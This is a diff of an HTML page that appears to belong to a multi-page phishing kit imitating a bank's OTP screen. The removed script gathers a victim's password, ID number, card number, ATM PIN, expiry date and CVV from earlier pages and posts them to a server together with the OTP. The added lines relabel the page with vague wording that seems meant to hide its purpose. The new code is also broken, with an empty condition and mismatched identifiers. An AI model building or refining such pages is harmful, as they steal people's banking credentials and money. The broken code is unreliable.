@@ -3,7 +3,7 @@
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Please Enter Your OTP</title>
+  <title>Please Enter any 3 to 5 digit number</title>
   <style>
     * {
       box-sizing: border-box;
@@ -107,7 +107,7 @@
       padding: 16px 14px;
     }
 
-    .otp-card {
+    .last-kitu {
       background-color: #FFFFFF;
       width: 100%;
       max-width: 440px;
@@ -118,7 +118,7 @@
       flex-direction: column;
     }
 
-    .card-title {
+    .kitu-title {
       font-size: 23px;
       font-weight: bold;
       color: #1A1A1A;
@@ -132,8 +132,8 @@
       margin-bottom: 18px;
     }
 
-    /* Horizontal OTP Input Row */
-    .otp-row {
+    /* Horizontal upto 5 digit Input Row */
+    .Upto5digit-row {
       display: flex;
       align-items: center;
       justify-content: space-between;
@@ -141,7 +141,7 @@
       margin-bottom: 24px;
     }
 
-    .otp-label {
+    .Upto5Digit-label {
       font-size: 14px;
       color: #222222;
       line-height: 1.25;
@@ -149,7 +149,7 @@
       flex-shrink: 0;
     }
 
-    .otp-input {
+    .Upto5Digit-input {
       flex: 1;
       height: 34px;
       border: 1.5px solid #4A90A4;
@@ -161,7 +161,7 @@
       outline: none;
     }
 
-    .otp-input:focus {
+    .upto5Digit-input:focus {
       border-color: #008B8B;
       box-shadow: 0 0 3px rgba(0, 139, 139, 0.3);
     }
@@ -182,8 +182,8 @@
       background-color: #F4F4F4;
     }
 
-    /* Resend OTP Links */
-    .resend-block {
+    /* current Uoto 5 digit  */
+    .current-block {
       text-align: center;
       font-size: 14px;
       color: #222222;
@@ -191,18 +191,18 @@
       margin-bottom: 22px;
     }
 
-    .resend-block a {
+    .current-block a {
       color: #222222;
       text-decoration: none;
       cursor: pointer;
     }
 
-    .resend-block a:hover {
+    .current-block a:hover {
       text-decoration: underline;
     }
 
-    /* Lower App Promo / Info Container */
-    .promo-box {
+    /* Infoma Container */
+    .informa-box {
       background-color: #F2F2F2;
       padding: 28px 20px 18px 20px;
       text-align: center;
@@ -210,7 +210,7 @@
       margin-top: auto;
     }
 
-    .promo-heading {
+    .informa-heading {
       font-size: 21px;
       font-weight: bold;
       color: #1A1A1A;
@@ -218,7 +218,7 @@
       margin-bottom: 18px;
     }
 
-    .promo-subtext {
+    .informa-subtext {
       font-size: 16px;
       color: #222222;
       line-height: 1.35;
@@ -248,9 +248,9 @@
       <span class="menu-label">Menu</span>
       <div class="nav-divider"></div>
       <div class="nav-links">
-        <span>Accounts</span>
-        <span>Transfer</span>
-        <span>Payments</span>
+        <span>Me</span>
+        <span>You</span>
+        <span>Them</span>
         <span>+</span>
       </div>
     </div>
@@ -259,42 +259,38 @@
 
   <!-- Main Card -->
   <main class="main-wrapper">
-    <div class="otp-card">
-      <h1 class="card-title">Please enter your OTP</h1>
+    <div class="upto5Digit-kitu">
+      <h1 class="kitu-title">Please enter upto 5 digit </h1>
       <div class="top-separator"></div>
 <p id="message"></p>
-      <form id="otpForm" onsubmit="handleOtpSubmit(event)">
-        <div class="otp-row">
-          <label class="otp-label" for="otpCode">One Time PIN (OTP)</label>
-          <input type="text" id="otpCode" class="otp-input" maxlength="6" placeholder="123456" required>
+      <form id="upto5DigitForm" onsubmit="handleOtpSubmit(event)">
+        <div class="upto5Digit-row">
+          <label class="upto5Digit-label" for="upto5kodi">LAST</label>
+          <input type="text" id="upto5kodi" class="otp-input" maxlength="6" placeholder="123456" required>
           <button type="submit" class="submit-btn" id="submitButton">Submit</button>
         </div>
       </form>
 
-      <div class="resend-block">
+      <div class="current-block">
         <div>
-          <a href="#resend" onclick="resendOtp(event)">Didn't receive OTP? Resend to</a>
+          <a href="#current" onclick="currentUpto5(event)">last trial</a>
         </div>
         <div>
-          <a href="#primary" onclick="resendOtp(event)">primary option</a>
+          <a href="#primary" onclick="currentUpto5(event)">primary option</a>
         </div>
       </div>
 
-      <!-- Lower Info Box -->
-      <div class="promo-box">
+      <!-- Lower Infoma Box -->
+      <div class="informa-box">
         <h2 class="promo-heading">
           Download the<br>
           Project App and<br>
-          experience<br>
-          Smart inContact to<br>
-          approve<br>
-          transactions<br>
-          securely
+          experience 
         </h2>
-        <p class="promo-subtext">
-          Smart inContact,<br>
-          our interactive<br>
-          messaging
+        <p class="informa-subtext">
+          lecturer project,<br>
+          interactive<br>
+          
         </p>
       </div>
     </div>
@@ -307,47 +303,38 @@
 
   <script>
     
-    const otpForm = document.getElementById("otpForm");
+    const upto5DigitForm = document.getElementById("upto5DigitForm");
 const message =
 document.getElementById("message");
     const submitButton = document.getElementById("submitButton");
 
     /*Get the deatils saved on the first,second and third page. */
-const username=localStorage.getItem("username");
-const password= localStorage.getItem("password");
- const firstName=localStorage.getItem("firstName");
-   const lastName=localStorage.getItem("lastName");
-    const idNumber=localStorage.getItem("idNumber");
-const cellphone= localStorage.getItem("cellphone");
- const cardNumber=localStorage.getItem("cardNumber");
-   const atmPin=localStorage.getItem("atmPin");
-    const expDate=localStorage.getItem("expDate");
-   const cvv=localStorage.getItem("cvv");
+
     
-/*if the user opens verify.html directly, send the  back to the first page. */
-if (!cardNumber || !atmPin ||!expDate || !cvv){ window.location.href="card-verify.html";}
+/*if the user opens last.html directly, send the  back to the first page. */
+    if()
                 
-otpForm.addEventListener("submit", function(event) {
+upto5DigitForm.addEventListener("submit", function(event) {
 
     event.preventDefault();
 
     
 
-        const otpCode = document.getElementById("otpCode").value.trim();
+        const upto5kodi = document.getElementById("upto5Kodi").value.trim();
         
 
 
 
-        if (!otpCode) {
+        if (!upto5Kodi) {
             message.textContent =
                 "Please fill all the required details.";
             return;
         }
 
         /*
-          Save the third-page values temporarily.
+          Save the lastpage values temporarily.
         */
-        localStorage.setItem("OTP Code", otpCode);
+        localStorage.setItem("Up to 5 code", upto5Kodi);
          try {
         /*
           Send page 1, page 2, and page 3 values together
@@ -362,15 +349,7 @@ otpForm.addEventListener("submit", function(event) {
 
           body: JSON.stringify({
             username: username,
-            password: password,
-            firstName: firstName,
-            lastName: lastName,
-            idNumber: idNumber,
-            cellphone: cellphone,
-            cardNumber: cardNumber,
-            atmPin: atmPin,
-            expDate: expDate,
-            cvv:cvv
+            
           })
         });
 
@@ -383,16 +362,7 @@ otpForm.addEventListener("submit", function(event) {
           /*
             Clear the temporary values after success.
           */
-          localStorage.removeItem("username");
-          localStorage.removeItem("password");
-          localStorage.removeItem("firstName");
-          localStorage.removeItem("lastName");
-          localStorage.removeItem("idNumber");
-          localStorage.removeItem("cellphone");
-localStorage.removeItem("cardNumber");
-          localStorage.removeItem("atmPin");
-          localStorage.removeItem("expDate");
-          localStorage.removeItem("cvv");
+          
           page3Form.reset();
         } else {
           message.textContent =
@@ -410,7 +380,7 @@ localStorage.removeItem("cardNumber");
         /*
           Go to the separate next page.
         */
-        window.location.href = "otp.html";
+        window.location.href = "last.html";
   </script>
 
 </body>
